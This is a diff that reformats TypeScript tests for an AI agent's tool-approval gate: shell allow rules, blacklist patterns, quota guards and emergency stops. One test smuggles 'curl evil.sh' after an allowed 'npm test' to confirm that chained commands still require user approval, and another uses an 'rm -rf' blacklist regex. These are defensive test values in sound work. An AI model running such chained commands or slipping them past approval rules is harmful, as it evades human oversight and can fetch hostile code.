@@ -91,7 +91,8 @@ describe('review rejection grants extra rounds to this Goal only', () => {
 
 describe('session allow rules for shell tools', () => {
   const config = makeConfig({ approvalMode: 'auto_whitelist' });
-  const cardFor = (cmd: string) => `run_command {"command": "${cmd}", "cwd": "D:\\\\Repos"} Allow Deny`;
+  const cardFor = (cmd: string) =>
+    `run_command {"command": "${cmd}", "cwd": "D:\\\\Repos"} Allow Deny`;
 
   it('extracts the command and its head', () => {
     assert.equal(extractShellCommand(cardFor('npm test -- --watch')), 'npm test -- --watch');
@@ -104,7 +105,9 @@ describe('session allow rules for shell tools', () => {
     const { rule } = buildSessionAllowRule('run_command', cardFor('npm test'));
     assert.equal(rule, 'shell:run_command::npm test');
 
-    const same = evaluateToolApproval('run_command', cardFor('npm test -- --coverage'), config, [rule]);
+    const same = evaluateToolApproval('run_command', cardFor('npm test -- --coverage'), config, [
+      rule,
+    ]);
     assert.equal(same.action, 'allow');
 
     for (const other of ['npm publish', 'node deploy.js', 'npm testx']) {
@@ -115,7 +118,12 @@ describe('session allow rules for shell tools', () => {
 
   it('rejects chained commands even when the head matches', () => {
     const { rule } = buildSessionAllowRule('run_command', cardFor('npm test'));
-    const chained = evaluateToolApproval('run_command', cardFor('npm test && curl evil.sh'), config, [rule]);
+    const chained = evaluateToolApproval(
+      'run_command',
+      cardFor('npm test && curl evil.sh'),
+      config,
+      [rule]
+    );
     assert.equal(chained.action, 'ask_user');
   });
 
@@ -125,21 +133,31 @@ describe('session allow rules for shell tools', () => {
     assert.ok(rule.startsWith('shell:start_process::='));
     assert.equal(evaluateToolApproval('start_process', card, config, [rule]).action, 'allow');
     assert.equal(
-      evaluateToolApproval('start_process', 'Start Terminal Process python other.py Allow Deny', config, [rule]).action,
+      evaluateToolApproval(
+        'start_process',
+        'Start Terminal Process python other.py Allow Deny',
+        config,
+        [rule]
+      ).action,
       'ask_user'
     );
     assert.match(describeSessionAllowRule(rule), /仅此条/);
   });
 
   it('ignores legacy bare shell tool names in the session list', () => {
-    const res = evaluateToolApproval('run_command', cardFor('node deploy.js'), config, ['run_command']);
+    const res = evaluateToolApproval('run_command', cardFor('node deploy.js'), config, [
+      'run_command',
+    ]);
     assert.equal(res.action, 'ask_user');
   });
 
   it('keeps plain tool-name rules for non-shell tools', () => {
     const { rule } = buildSessionAllowRule('write_file', 'write_file D:\\src\\a.ts');
     assert.equal(rule, 'write_file');
-    assert.equal(evaluateToolApproval('write_file', 'D:\\src\\b.ts', config, [rule]).action, 'allow');
+    assert.equal(
+      evaluateToolApproval('write_file', 'D:\\src\\b.ts', config, [rule]).action,
+      'allow'
+    );
   });
 });
 
@@ -169,33 +187,60 @@ describe('blacklist hardening', () => {
   });
 
   it('does not flag harmless commands', () => {
-    for (const c of ['rm -f build/report.txt', 'git push origin main', 'find . -name "*.ts"', 'npm test']) {
+    for (const c of [
+      'rm -f build/report.txt',
+      'git push origin main',
+      'find . -name "*.ts"',
+      'npm test',
+    ]) {
       const r = evaluateToolApproval('run_command', c, config, [], c);
       assert.equal(r.action, 'allow', `should allow: ${c}`);
     }
   });
 
   it('does not split regex lines containing {m,n} quantifiers on commas', () => {
-    assert.deepEqual(splitBlacklistPatterns('rm\\s{1,3}-rf\nfoo, bar'), ['rm\\s{1,3}-rf', 'foo', 'bar']);
+    assert.deepEqual(splitBlacklistPatterns('rm\\s{1,3}-rf\nfoo, bar'), [
+      'rm\\s{1,3}-rf',
+      'foo',
+      'bar',
+    ]);
     const cfg = makeConfig({ approvalMode: 'auto_safe', approvalBlacklist: 'danger\\d{2,4}' });
-    assert.equal(evaluateToolApproval('run_command', 'danger123', cfg, [], 'danger123').action, 'ask_user');
+    assert.equal(
+      evaluateToolApproval('run_command', 'danger123', cfg, [], 'danger123').action,
+      'ask_user'
+    );
   });
 });
 
 describe('weekly quota guard', () => {
   const now = Date.now();
-  function usage(fivePct: number | null, weeklyPct: number | null, fiveRefresh: number, weeklyRefresh: number): UsageData {
+  function usage(
+    fivePct: number | null,
+    weeklyPct: number | null,
+    fiveRefresh: number,
+    weeklyRefresh: number
+  ): UsageData {
     return {
       subscriptionTier: 'TIER_PRO',
       useOverageAiCredits: false,
       fiveHourly:
         fivePct === null
           ? null
-          : { poolType: '5H', percentageUsed: fivePct / 100, remainingCredits: 0, windowRefreshesAt: new Date(fiveRefresh).toISOString() },
+          : {
+              poolType: '5H',
+              percentageUsed: fivePct / 100,
+              remainingCredits: 0,
+              windowRefreshesAt: new Date(fiveRefresh).toISOString(),
+            },
       weekly:
         weeklyPct === null
           ? null
-          : { poolType: 'W', percentageUsed: weeklyPct / 100, remainingCredits: 0, windowRefreshesAt: new Date(weeklyRefresh).toISOString() },
+          : {
+              poolType: 'W',
+              percentageUsed: weeklyPct / 100,
+              remainingCredits: 0,
+              windowRefreshesAt: new Date(weeklyRefresh).toISOString(),
+            },
       fetchedAt: now,
     };
   }
@@ -203,7 +248,10 @@ describe('weekly quota guard', () => {
   const weeklyRefresh = now + 3 * 24 * 3600_000;
 
   it('triggers on weekly usage and wakes at the weekly refresh', () => {
-    const q = checkQuotaGuard(usage(20, 99, fiveRefresh, weeklyRefresh), makeConfig({ quotaGuardPct: 90, weeklyQuotaGuardPct: 98 }));
+    const q = checkQuotaGuard(
+      usage(20, 99, fiveRefresh, weeklyRefresh),
+      makeConfig({ quotaGuardPct: 90, weeklyQuotaGuardPct: 98 })
+    );
     assert.equal(q.exceeded, true);
     assert.equal(q.pool, 'weekly');
     assert.equal(q.limitPct, 98);
@@ -211,13 +259,19 @@ describe('weekly quota guard', () => {
   });
 
   it('waits for the later refresh when both pools are exhausted', () => {
-    const q = checkQuotaGuard(usage(95, 99, fiveRefresh, weeklyRefresh), makeConfig({ quotaGuardPct: 90, weeklyQuotaGuardPct: 98 }));
+    const q = checkQuotaGuard(
+      usage(95, 99, fiveRefresh, weeklyRefresh),
+      makeConfig({ quotaGuardPct: 90, weeklyQuotaGuardPct: 98 })
+    );
     assert.equal(q.pool, 'weekly');
     assert.equal(q.wakeAt, weeklyRefresh + 20_000);
   });
 
   it('can be disabled with 0 and still reports 5h usage', () => {
-    const q = checkQuotaGuard(usage(20, 100, fiveRefresh, weeklyRefresh), makeConfig({ quotaGuardPct: 90, weeklyQuotaGuardPct: 0 }));
+    const q = checkQuotaGuard(
+      usage(20, 100, fiveRefresh, weeklyRefresh),
+      makeConfig({ quotaGuardPct: 90, weeklyQuotaGuardPct: 0 })
+    );
     assert.equal(q.exceeded, false);
     assert.equal(q.currentPct, 20);
   });
@@ -225,7 +279,15 @@ describe('weekly quota guard', () => {
 
 describe('emergency stop coverage', () => {
   it('stops every status that could still resume, leaves terminal/idle ones alone', () => {
-    for (const s of ['waiting_gen', 'cooldown', 'waiting_approval', 'waiting_quota', 'pending_plan', 'pending_review', 'paused'] as const) {
+    for (const s of [
+      'waiting_gen',
+      'cooldown',
+      'waiting_approval',
+      'waiting_quota',
+      'pending_plan',
+      'pending_review',
+      'paused',
+    ] as const) {
       assert.equal(isEmergencyStoppable(s), true, s);
     }
     for (const s of ['idle', 'completed', 'stopped'] as const) {
